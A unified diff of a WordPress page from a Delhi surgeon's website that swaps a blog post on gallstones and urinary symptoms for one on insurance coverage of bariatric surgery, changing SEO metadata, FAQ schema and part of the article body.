@@ -1,3 +1,6 @@
+<?php
+// Clean extensionless URL page
+?>
 <!DOCTYPE html>
 <html lang="en" prefix="og: https://ogp.me/ns#">
 <head>
@@ -7,43 +10,38 @@
 		<style>img:is([sizes="auto" i], [sizes^="auto," i]) { contain-intrinsic-size: 3000px 1500px }</style>
 	
 <!-- Search Engine Optimization by Rank Math - https://rankmath.com/ -->
-<title>Do Gallstones Cause Urinary Problems? {Doctor Guide}</title>
-<meta name="description" content="Questions like “do gallstones cause urinary problems” are often raised by patients because the symptoms of gallstones can sometimes mimic urinary issues."/>
+<title>Is Bariatric Surgery Covered by Insurance? {2026 Guide}</title>
+<meta name="description" content="Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options."/>
 <meta name="robots" content="follow, index, max-snippet:-1, max-video-preview:-1, max-image-preview:large"/>
-<link rel="canonical" href="/do-gallstones-cause-urinary-problems/" />
+<link rel="canonical" href="/is-bariatric-surgery-covered-by-insurance/" />
 <meta property="og:locale" content="en_US" />
 <meta property="og:type" content="article" />
-<meta property="og:title" content="Do Gallstones Cause Urinary Problems? {Doctor Guide}" />
-<meta property="og:description" content="Questions like “do gallstones cause urinary problems” are often raised by patients because the symptoms of gallstones can sometimes mimic urinary issues." />
-<meta property="og:url" content="https://pawanindralal.com/do-gallstones-cause-urinary-problems/" />
+<meta property="og:title" content="Is Bariatric Surgery Covered by Insurance? {2026 Guide}" />
+<meta property="og:description" content="Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options." />
+<meta property="og:url" content="https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/" />
 <meta property="og:site_name" content="Dr. Pawanindra Lal" />
-<meta property="article:tag" content="can gallstones cause blood in urine" />
-<meta property="article:tag" content="can gallstones cause kidney infection" />
-<meta property="article:tag" content="can gallstones cause uti" />
-<meta property="article:tag" content="can gallstones cause uti symptoms" />
-<meta property="article:tag" content="Do Gallstones Cause Urinary Problems" />
-<meta property="article:tag" content="Dr. Pawanindra Lal" />
-<meta property="article:tag" content="Gallbladder Surgeon in Delhi" />
-<meta property="article:tag" content="gallbladder uti symptoms" />
-<meta property="article:section" content="Blog" />
-<meta property="og:updated_time" content="2025-09-18T09:16:17+00:00" />
-<meta property="og:image" content="/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png" />
-<meta property="og:image:secure_url" content="/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png" />
-<meta property="og:image:width" content="1024" />
-<meta property="og:image:height" content="1024" />
-<meta property="og:image:alt" content="do gallstones cause urinary problems" />
-<meta property="og:image:type" content="image/png" />
-<meta property="article:published_time" content="2025-09-18T08:45:46+00:00" />
-<meta property="article:modified_time" content="2025-09-18T09:16:17+00:00" />
+<meta property="article:tag" content="health insurance for bariatric surgery" />
+<meta property="article:tag" content="Is Bariatric Surgery Covered by Insurance" />
+<meta property="article:tag" content="is bariatric surgery covered by insurance in india" />
+<meta property="article:section" content="Bariatric Surgery" />
+<meta property="og:updated_time" content="2026-04-29T10:35:59+00:00" />
+<meta property="og:image" content="/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg" />
+<meta property="og:image:secure_url" content="/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg" />
+<meta property="og:image:width" content="1200" />
+<meta property="og:image:height" content="675" />
+<meta property="og:image:alt" content="Is Bariatric Surgery Covered by Insurance" />
+<meta property="og:image:type" content="image/jpeg" />
+<meta property="article:published_time" content="2026-04-29T10:31:40+00:00" />
+<meta property="article:modified_time" content="2026-04-29T10:35:59+00:00" />
 <meta name="twitter:card" content="summary_large_image" />
-<meta name="twitter:title" content="Do Gallstones Cause Urinary Problems? {Doctor Guide}" />
-<meta name="twitter:description" content="Questions like “do gallstones cause urinary problems” are often raised by patients because the symptoms of gallstones can sometimes mimic urinary issues." />
-<meta name="twitter:image" content="/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png" />
+<meta name="twitter:title" content="Is Bariatric Surgery Covered by Insurance? {2026 Guide}" />
+<meta name="twitter:description" content="Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options." />
+<meta name="twitter:image" content="/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg" />
 <meta name="twitter:label1" content="Written by" />
 <meta name="twitter:data1" content="admin09" />
 <meta name="twitter:label2" content="Time to read" />
-<meta name="twitter:data2" content="6 minutes" />
-<script type="application/ld+json" class="rank-math-schema">{"@context":"https://schema.org","@graph":[{"@type":["Organization","Person"],"@id":"https://pawanindralal.com/#person","name":"Dr. Pawanindra Lal","url":"https://pawanindralal.com","email":"profplal@gmail.com","address":{"@type":"PostalAddress","streetAddress":"Gate No. 10, 2nd Floor, Indraprastha Apollo Hospital Room No. 1257","addressLocality":"Jasola Vihar","addressRegion":"New Delhi, Delhi","postalCode":"110076"},"logo":{"@type":"ImageObject","@id":"https://pawanindralal.com/#logo","url":"/wp-content/uploads/2021/11/logo-urban-nest.png","contentUrl":"/wp-content/uploads/2021/11/logo-urban-nest.png","caption":"Dr. Pawanindra Lal","inLanguage":"en","width":"167","height":"60"},"telephone":"9891209609","image":{"@id":"https://pawanindralal.com/#logo"}},{"@type":"WebSite","@id":"https://pawanindralal.com/#website","url":"https://pawanindralal.com","name":"Dr. Pawanindra Lal","publisher":{"@id":"https://pawanindralal.com/#person"},"inLanguage":"en"},{"@type":"ImageObject","@id":"/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png","url":"/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png","width":"1024","height":"1024","caption":"do gallstones cause urinary problems","inLanguage":"en"},{"@type":"BreadcrumbList","@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#breadcrumb","itemListElement":[{"@type":"ListItem","position":"1","item":{"@id":"https://pawanindralal.com","name":"Home"}},{"@type":"ListItem","position":"2","item":{"@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/","name":"Do Gallstones Cause Urinary Problems? {Doctor Guide}"}}]},{"@type":["WebPage","FAQPage"],"@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#webpage","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/","name":"Do Gallstones Cause Urinary Problems? {Doctor Guide}","datePublished":"2025-09-18T08:45:46+00:00","dateModified":"2025-09-18T09:16:17+00:00","isPartOf":{"@id":"https://pawanindralal.com/#website"},"primaryImageOfPage":{"@id":"/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png"},"inLanguage":"en","breadcrumb":{"@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#breadcrumb"},"mainEntity":[{"@type":"Question","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#faq-question-1758185031872","name":"Do Gallstones directly cause urinary problems?","acceptedAnswer":{"@type":"Answer","text":"No, gallstones affect the gallbladder, not the urinary system. But symptoms may overlap, leading to confusion."}},{"@type":"Question","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#faq-question-1758185057178","name":"Can Gallstones cause UTI?","acceptedAnswer":{"@type":"Answer","text":"Gallstones don\u2019t directly cause UTI, but severe infection from gallstones can weaken immunity, making UTIs more likely."}},{"@type":"Question","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#faq-question-1758185073107","name":"Can Gallstones cause blood in urine?","acceptedAnswer":{"@type":"Answer","text":"Not directly. Blood in urine is usually due to kidney stones or UTIs. But co-existing conditions may create overlap."}},{"@type":"Question","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#faq-question-1758185090078","name":"What is the best treatment for Gallstones?","acceptedAnswer":{"@type":"Answer","text":"Surgery (cholecystectomy) is the most reliable treatment, especially for recurrent symptoms."}},{"@type":"Question","url":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#faq-question-1758185119133","name":"How do I know if my pain is from gallstones or a urinary problem?","acceptedAnswer":{"@type":"Answer","text":"Gallstones cause pain after fatty meals and in the upper abdomen, while urinary problems cause burning urination, frequent urination, or hematuria."}}]},{"@type":"Person","@id":"https://pawanindralal.com/author/admin09/","name":"admin09","url":"https://pawanindralal.com/author/admin09/","image":{"@type":"ImageObject","@id":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","url":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","caption":"admin09","inLanguage":"en"},"sameAs":["http://localhost/wordpress_pawanindralal"]},{"@type":"BlogPosting","headline":"Do Gallstones Cause Urinary Problems? {Doctor Guide}","keywords":"Gallstones","datePublished":"2025-09-18T08:45:46+00:00","dateModified":"2025-09-18T09:16:17+00:00","author":{"@id":"https://pawanindralal.com/author/admin09/","name":"admin09"},"publisher":{"@id":"https://pawanindralal.com/#person"},"description":"Questions like \u201cdo gallstones cause urinary problems\u201d are often raised by patients because the symptoms of gallstones can sometimes mimic urinary issues.","name":"Do Gallstones Cause Urinary Problems? {Doctor Guide}","@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#richSnippet","isPartOf":{"@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#webpage"},"image":{"@id":"/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png"},"inLanguage":"en","mainEntityOfPage":{"@id":"https://pawanindralal.com/do-gallstones-cause-urinary-problems/#webpage"}}]}</script>
+<meta name="twitter:data2" content="5 minutes" />
+<script type="application/ld+json" class="rank-math-schema">{"@context":"https://schema.org","@graph":[{"@type":["Organization","Person"],"@id":"https://pawanindralal.com/#person","name":"Dr. Pawanindra Lal","url":"https://pawanindralal.com","email":"profplal@gmail.com","address":{"@type":"PostalAddress","streetAddress":"Gate No. 10, 2nd Floor, Indraprastha Apollo Hospital Room No. 1257","addressLocality":"Jasola Vihar","addressRegion":"New Delhi, Delhi","postalCode":"110076"},"logo":{"@type":"ImageObject","@id":"https://pawanindralal.com/#logo","url":"/wp-content/uploads/2021/11/logo-urban-nest.png","contentUrl":"/wp-content/uploads/2021/11/logo-urban-nest.png","caption":"Dr. Pawanindra Lal","inLanguage":"en","width":"167","height":"60"},"telephone":"9891209609","image":{"@id":"https://pawanindralal.com/#logo"}},{"@type":"WebSite","@id":"https://pawanindralal.com/#website","url":"https://pawanindralal.com","name":"Dr. Pawanindra Lal","publisher":{"@id":"https://pawanindralal.com/#person"},"inLanguage":"en"},{"@type":"ImageObject","@id":"/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg","url":"/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg","width":"1200","height":"675","caption":"Is Bariatric Surgery Covered by Insurance","inLanguage":"en"},{"@type":"BreadcrumbList","@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#breadcrumb","itemListElement":[{"@type":"ListItem","position":"1","item":{"@id":"https://pawanindralal.com","name":"Home"}},{"@type":"ListItem","position":"2","item":{"@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/","name":"Is Bariatric Surgery Covered by Insurance? {2026 Guide}"}}]},{"@type":["WebPage","FAQPage"],"@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#webpage","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/","name":"Is Bariatric Surgery Covered by Insurance? {2026 Guide}","datePublished":"2026-04-29T10:31:40+00:00","dateModified":"2026-04-29T10:35:59+00:00","isPartOf":{"@id":"https://pawanindralal.com/#website"},"primaryImageOfPage":{"@id":"/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg"},"inLanguage":"en","breadcrumb":{"@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#breadcrumb"},"mainEntity":[{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458460844","name":"Is bariatric surgery covered by insurance?","acceptedAnswer":{"@type":"Answer","text":"Yes, most health insurance policies cover it if it is medically necessary."}},{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458476967","name":"What is the BMI requirement?","acceptedAnswer":{"@type":"Answer","text":"Usually:<br>BMI \u2265 40, or<br>BMI \u2265 35 with health conditions"}},{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458489753","name":"Does insurance cover the full cost?","acceptedAnswer":{"@type":"Answer","text":"Not always. It depends on your policy and coverage limits."}},{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458501284","name":"Is bariatric surgery considered cosmetic?","acceptedAnswer":{"@type":"Answer","text":"No, when done for health reasons, it is a medical treatment."}},{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458524618","name":"Can insurance claims be rejected?","acceptedAnswer":{"@type":"Answer","text":"Yes, if the eligibility criteria are not met or the documents are incomplete."}},{"@type":"Question","url":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#faq-question-1777458530274","name":"Should I consult a specialist before applying?","acceptedAnswer":{"@type":"Answer","text":"Yes, consulting an expert like <strong><a href=\"https://pawanindralal.com/\">Dr. Pawanindra Lal</a></strong> helps improve approval chances and ensures proper guidance."}}]},{"@type":"Person","@id":"https://pawanindralal.com/author/admin09/","name":"admin09","url":"https://pawanindralal.com/author/admin09/","image":{"@type":"ImageObject","@id":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","url":"https://secure.gravatar.com/avatar/dd768ec763eea2ee6662c7419573e3fa4f07b04adca2645a16e32891f235556e?s=96&amp;d=mm&amp;r=g","caption":"admin09","inLanguage":"en"},"sameAs":["http://localhost/wordpress_pawanindralal"]},{"@type":"BlogPosting","headline":"Is Bariatric Surgery Covered by Insurance? {2026 Guide}","keywords":"bariatric surgery","datePublished":"2026-04-29T10:31:40+00:00","dateModified":"2026-04-29T10:35:59+00:00","author":{"@id":"https://pawanindralal.com/author/admin09/","name":"admin09"},"publisher":{"@id":"https://pawanindralal.com/#person"},"description":"Is bariatric surgery covered by insurance? Learn about bariatric surgery insurance coverage, eligibility criteria, waiting periods, and health insurance options.","name":"Is Bariatric Surgery Covered by Insurance? {2026 Guide}","@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#richSnippet","isPartOf":{"@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#webpage"},"image":{"@id":"/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg"},"inLanguage":"en","mainEntityOfPage":{"@id":"https://pawanindralal.com/is-bariatric-surgery-covered-by-insurance/#webpage"}}]}</script>
 <!-- /Rank Math WordPress SEO plugin -->
 
 <link rel='dns-prefetch' href='//fonts.googleapis.com' />
@@ -51,7 +49,7 @@
 <link href='https://fonts.gstatic.com' crossorigin='anonymous' rel='preconnect' />
 <link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Feed" href="/feed/" />
 <link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Comments Feed" href="/comments/feed/" />
-<link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Do Gallstones Cause Urinary Problems? {Doctor Guide} Comments Feed" href="/do-gallstones-cause-urinary-problems/feed/" />
+<link rel="alternate" type="application/rss+xml" title="pawanindralal &raquo; Is Bariatric Surgery Covered by Insurance? {2026 Guide} Comments Feed" href="/is-bariatric-surgery-covered-by-insurance/feed/" />
 <script>
 window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16.0.1\/72x72\/","ext":".png","svgUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16.0.1\/svg\/","svgExt":".svg","source":{"concatemoji":"\/wp-includes\/js\/wp-emoji-release.min.js?ver=6.8.5"}};
 /*! This file is auto-generated */
@@ -177,22 +175,12 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
 
 		</script><script src="/wp-includes/js/jquery/jquery.min.js?ver=3.7.1" id="jquery-core-js"></script>
 <script src="/wp-includes/js/jquery/jquery-migrate.min.js?ver=3.4.1" id="jquery-migrate-js"></script>
-<link rel="https://api.w.org/" href="/wp-json/" /><link rel="alternate" title="JSON" type="application/json" href="/wp-json/wp/v2/posts/2517" /><link rel="EditURI" type="application/rsd+xml" title="RSD" href="/xmlrpc.php?rsd" />
+<link rel="https://api.w.org/" href="/wp-json/" /><link rel="alternate" title="JSON" type="application/json" href="/wp-json/wp/v2/posts/2758" /><link rel="EditURI" type="application/rsd+xml" title="RSD" href="/xmlrpc.php?rsd" />
 <meta name="generator" content="WordPress 6.8.5" />
-<link rel='shortlink' href='/?p=2517' />
-<link rel="alternate" title="oEmbed (JSON)" type="application/json+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fdo-gallstones-cause-urinary-problems%2F" />
-<link rel="alternate" title="oEmbed (XML)" type="text/xml+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fdo-gallstones-cause-urinary-problems%2F&#038;format=xml" />
-<script type="application/ld+json">{
-    "@context": "https://schema.org/",
-    "@type": "CreativeWorkSeries",
-    "name": "Do Gallstones Cause Urinary Problems? {Doctor Guide}",
-    "aggregateRating": {
-        "@type": "AggregateRating",
-        "ratingValue": "4.7",
-        "bestRating": "5",
-        "ratingCount": "4"
-    }
-}</script><style>
+<link rel='shortlink' href='/?p=2758' />
+<link rel="alternate" title="oEmbed (JSON)" type="application/json+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fis-bariatric-surgery-covered-by-insurance%2F" />
+<link rel="alternate" title="oEmbed (XML)" type="text/xml+oembed" href="/wp-json/oembed/1.0/embed?url=https%3A%2F%2Fpawanindralal.com%2Fis-bariatric-surgery-covered-by-insurance%2F&#038;format=xml" />
+<style>
         body {
             margin: 0;
             padding: 0;
@@ -344,6 +332,15 @@ window._wpemojiSettings = {"baseUrl":"https:\/\/s.w.org\/images\/core\/emoji\/16
             window.open('https://wa.me/+919891209609', '_blank');
         }
     </script>
+
+<div id="dpdp-cookie-banner" class="dpdp-cookie-banner" role="region" aria-label="Privacy and Cookie Notice" hidden>
+  <div class="dpdp-cookie-inner">
+    <p class="dpdp-cookie-text">We use essential cookies and process enquiry data solely to respond to your consultation requests in accordance with India&rsquo;s <strong>DPDP Act, 2023</strong>. Read our <a href="/privacy-policy/">Privacy Policy</a>.</p>
+    <div class="dpdp-cookie-actions">
+      <button type="button" id="dpdp-cookie-accept" class="dpdp-cookie-btn">Accept &amp; Continue</button>
+    </div>
+  </div>
+</div>
 </body>
 <link rel="pingback" href="/xmlrpc.php">
 <meta name="generator" content="Elementor 4.0.6; features: e_font_icon_svg, additional_custom_breakpoints; settings: css_print_method-internal, google_font-enabled, font_display-swap">
@@ -485,7 +482,7 @@ body {
 		</style>
 		</head>
 
-<body itemtype='https://schema.org/Blog' itemscope='itemscope' class="wp-singular post-template-default single single-post postid-2517 single-format-standard wp-custom-logo wp-embed-responsive wp-theme-astra ast-desktop ast-separate-container ast-two-container ast-no-sidebar astra-4.13.1 ast-blog-single-style-1 ast-single-post ast-inherit-site-logo-transparent ast-theme-transparent-header ast-hfb-header ast-normal-title-enabled elementor-default elementor-kit-307">
+<body itemtype='https://schema.org/Blog' itemscope='itemscope' class="wp-singular post-template-default single single-post postid-2758 single-format-standard wp-custom-logo wp-embed-responsive wp-theme-astra ast-desktop ast-separate-container ast-two-container ast-no-sidebar astra-4.13.1 ast-blog-single-style-1 ast-single-post ast-inherit-site-logo-transparent ast-theme-transparent-header ast-hfb-header ast-normal-title-enabled elementor-default elementor-kit-307">
 			<script>
 			(function(){var w=document.documentElement.clientWidth;if(w>0&&w<=921){document.body.classList.add('ast-header-break-point');document.body.classList.remove('ast-desktop');}})();
 			</script>
@@ -642,7 +639,7 @@ class="hfeed site" id="page">
 				
 
 <article
-class="post-2517 post type-post status-publish format-standard has-post-thumbnail hentry category-blog tag-can-gallstones-cause-blood-in-urine tag-can-gallstones-cause-kidney-infection tag-can-gallstones-cause-uti tag-can-gallstones-cause-uti-symptoms tag-do-gallstones-cause-urinary-problems tag-dr-pawanindra-lal tag-gallbladder-surgeon-in-delhi tag-gallbladder-uti-symptoms ast-article-single" id="post-2517" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
+class="post-2758 post type-post status-publish format-standard has-post-thumbnail hentry category-bariatric-surgery tag-health-insurance-for-bariatric-surgery tag-is-bariatric-surgery-covered-by-insurance tag-is-bariatric-surgery-covered-by-insurance-in-india ast-article-single" id="post-2758" itemtype="https://schema.org/CreativeWork" itemscope="itemscope">
 
 	
 	
@@ -653,10 +650,10 @@ class="post-2517 post type-post status-publish format-standard has-post-thumbnai
 		<header class="entry-header ">
 
 			
-			<div class="post-thumb-img-content post-thumb"><img fetchpriority="high" width="1024" height="1024" src="/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png" class="attachment-large size-large wp-post-image" alt="do gallstones cause urinary problems" itemprop="image" decoding="async" srcset="/wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh.png 1024w, /wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh-300x300.png 300w, /wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh-150x150.png 150w, /wp-content/uploads/2025/09/Gemini_Generated_Image_nvvhxwnvvhxwnvvh-768x768.png 768w" sizes="(max-width: 1024px) 100vw, 1024px" /></div><h1 class="entry-title" itemprop="headline">Do Gallstones Cause Urinary Problems? {Doctor Guide}</h1><div class="entry-meta">			<span class="comments-link">
-				<a href="/do-gallstones-cause-urinary-problems/#respond">Leave a Comment</a>			</span>
+			<div class="post-thumb-img-content post-thumb"><img fetchpriority="high" width="1024" height="576" src="/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902-1024x576.jpg" class="attachment-large size-large wp-post-image" alt="Is Bariatric Surgery Covered by Insurance" itemprop="image" decoding="async" srcset="/wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902-1024x576.jpg 1024w, /wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902-300x169.jpg 300w, /wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902-768x432.jpg 768w, /wp-content/uploads/2026/04/596701b0526d2936cace6ceddbbd1902.jpg 1200w" sizes="(max-width: 1024px) 100vw, 1024px" /></div><h1 class="entry-title" itemprop="headline">Is Bariatric Surgery Covered by Insurance? {2026 Guide}</h1><div class="entry-meta">			<span class="comments-link">
+				<a href="/is-bariatric-surgery-covered-by-insurance/#respond">Leave a Comment</a>			</span>
 
-			 / <span class="ast-terms-link"><a href="/category/blog/" class="">Blog</a></span> / By <span class="posted-by vcard author" itemtype="https://schema.org/Person" itemscope="itemscope" itemprop="author">			<a title="View all posts by admin09"
+			 / <span class="ast-terms-link"><a href="/services/bariatric-surgeon-in-delhi/" class="">Bariatric Surgery</a></span> / By <span class="posted-by vcard author" itemtype="https://schema.org/Person" itemscope="itemscope" itemprop="author">			<a title="View all posts by admin09"
 				href="/author/admin09/" rel="author"
 				class="url fn n" itemprop="url"				>
 				<span
@@ -678,7 +675,7 @@ class="post-2517 post type-post status-publish format-standard has-post-thumbnai
 		
 
 <div class="kk-star-ratings kksr-auto kksr-align-left kksr-valign-top"
-    data-payload='{&quot;align&quot;:&quot;left&quot;,&quot;id&quot;:&quot;2517&quot;,&quot;slug&quot;:&quot;default&quot;,&quot;valign&quot;:&quot;top&quot;,&quot;ignore&quot;:&quot;&quot;,&quot;reference&quot;:&quot;auto&quot;,&quot;class&quot;:&quot;&quot;,&quot;count&quot;:&quot;4&quot;,&quot;legendonly&quot;:&quot;&quot;,&quot;readonly&quot;:&quot;&quot;,&quot;score&quot;:&quot;4.7&quot;,&quot;starsonly&quot;:&quot;&quot;,&quot;best&quot;:&quot;5&quot;,&quot;gap&quot;:&quot;5&quot;,&quot;greet&quot;:&quot;Rate this post&quot;,&quot;legend&quot;:&quot;4.7\/5 - (4 votes)&quot;,&quot;size&quot;:&quot;24&quot;,&quot;title&quot;:&quot;Do Gallstones Cause Urinary Problems? {Doctor Guide}&quot;,&quot;width&quot;:&quot;133.8&quot;,&quot;_legend&quot;:&quot;{score}\/{best} - ({count} {votes})&quot;,&quot;font_factor&quot;:&quot;1.25&quot;}'>
+    data-payload='{&quot;align&quot;:&quot;left&quot;,&quot;id&quot;:&quot;2758&quot;,&quot;slug&quot;:&quot;default&quot;,&quot;valign&quot;:&quot;top&quot;,&quot;ignore&quot;:&quot;&quot;,&quot;reference&quot;:&quot;auto&quot;,&quot;class&quot;:&quot;&quot;,&quot;count&quot;:&quot;0&quot;,&quot;legendonly&quot;:&quot;&quot;,&quot;readonly&quot;:&quot;&quot;,&quot;score&quot;:&quot;0&quot;,&quot;starsonly&quot;:&quot;&quot;,&quot;best&quot;:&quot;5&quot;,&quot;gap&quot;:&quot;5&quot;,&quot;greet&quot;:&quot;Rate this post&quot;,&quot;legend&quot;:&quot;0\/5 - (0 votes)&quot;,&quot;size&quot;:&quot;24&quot;,&quot;title&quot;:&quot;Is Bariatric Surgery Covered by Insurance? {2026 Guide}&quot;,&quot;width&quot;:&quot;0&quot;,&quot;_legend&quot;:&quot;{score}\/{best} - ({count} {votes})&quot;,&quot;font_factor&quot;:&quot;1.25&quot;}'>
             
 <div class="kksr-stars">
     
@@ -710,7 +707,7 @@ class="post-2517 post type-post status-publish format-standard has-post-thumbnai
         </div>
     </div>
     
-<div class="kksr-stars-active" style="width: 133.8px;">
+<div class="kksr-stars-active" style="width: 0px;">
             <div class="kksr-star" style="padding-right: 5px">
             
 
@@ -741,423 +738,724 @@ class="post-2517 post type-post status-publish format-standard has-post-thumbnai
                 
 
 <div class="kksr-legend" style="font-size: 19.2px;">
-            4.7/5 - (4 votes)    </div>
+            <span class="kksr-muted">Rate this post</span>
+    </div>
     </div>
 
-<p>Gallstones are small, hardened deposits that form inside the gallbladder. They are mostly made up of cholesterol, bile salts, and other digestive fluids. While gallstones are commonly associated with abdominal pain, nausea, or digestive discomfort, many people wonder if they can also affect the urinary system. Questions like <em>“<strong><a href="/do-gallstones-cause-urinary-problems/">do gallstones cause urinary problems</a></strong>”</em> or <em>“can gallstones cause UTI”</em> are often raised by patients because the symptoms of gallstones can sometimes mimic urinary issues.</p>
-
-
-
-<p>In this blog, we will explore how gallstones may overlap with urinary symptoms, whether they can trigger infections like UTIs, and what patients need to know about diagnosis and treatment. For advanced care, consulting an expert like <strong><a href="/">Dr. Pawanindra Lal</a></strong>, an experienced <strong><a href="/services/gallbladder-surgeon-in-delhi/">Gallbladder Surgeon in Delhi</a></strong>, can help in understanding and managing these conditions effectively.</p>
-
-
-
-<style>
-.cta-box {
-  background: #0d1b2a;
-  color: #fff;
-  text-align: center;
-  padding: 40px 20px;
-  border-radius: 10px;
-  position: relative;
-  font-family: Arial, sans-serif;
-}
-
-.cta-box h2 {
-  font-size: 26px;
-  margin-bottom: 20px;
-  color: #ffffff; /* White heading */
-}
-
-.cta-buttons {
-  display: flex;
-  justify-content: center;
-  gap: 15px;
-  flex-wrap: wrap;
-}
-
-.cta-buttons a {
-  display: flex;
-  align-items: center;
-  gap: 8px;
-  background: #1b263b;
-  color: #fff;
-  padding: 12px 20px;
-  text-decoration: none;
-  border-radius: 6px;
-  font-size: 16px;
-  font-weight: bold;
-  transition: 0.3s;
-}
-
-.cta-buttons a:hover {
-  background: #0077b6;
-}
-
-.cta-buttons img {
-  width: 22px;
-  height: 22px;
-}
-</style>
-
-<div class="cta-box">
-  <h2>Experience Advanced Gallbladder Surgery With Dr. Pawanindra Lal!</h2>
-  <div class="cta-buttons">
-    <!-- Callback with Red Phone Icon -->
-    <a href="tel:9891209609">
-      <img decoding="async" src="https://cdn-icons-png.flaticon.com/512/724/724664.png" alt="Callback Icon"> Request Callback
-    </a>
-    <!-- WhatsApp -->
-    <a href="https://wa.me/9891209609" target="_blank" style="background:#25D366;" rel="noopener">
-      <img decoding="async" src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg" alt="WhatsApp"> Chat on WhatsApp
-    </a>
-  </div>
-</div>
-
-
-
-<h3 class="wp-block-heading">Understanding Gallstones</h3>
-
-
-
-<p>Gallstones are hardened deposits that form inside the gallbladder, a small pear-shaped organ located beneath the liver. The gallbladder’s role is to store and release bile, which helps in digesting fats. When the balance of substances like cholesterol, bile salts, and bilirubin in bile is disturbed, stones may form.</p>
-
-
-
-<p>These stones can vary in size — from as small as a grain of sand to as large as a golf ball. Some people may have just one stone, while others can develop multiple stones. Many gallstones remain “silent,” meaning they do not cause noticeable symptoms and are often discovered by chance during imaging tests for other health issues.</p>
-
-
-
-<h3 class="wp-block-heading">Symptoms of Gallstones</h3>
-
-
-
-<p>While gallstones can be symptomless, they often make themselves known when they obstruct the flow of bile. This blockage creates intense discomfort, known as a gallbladder attack or biliary colic.</p>
-
-
-
-<h4 class="wp-block-heading"><strong>Common symptoms include:</strong></h4>
-
-
-
-<ul class="wp-block-list">
-<li>Sudden, sharp pain in the upper right or middle abdomen.</li>
-
-
-
-<li>Pain radiating to the right shoulder or back.</li>
-
-
-
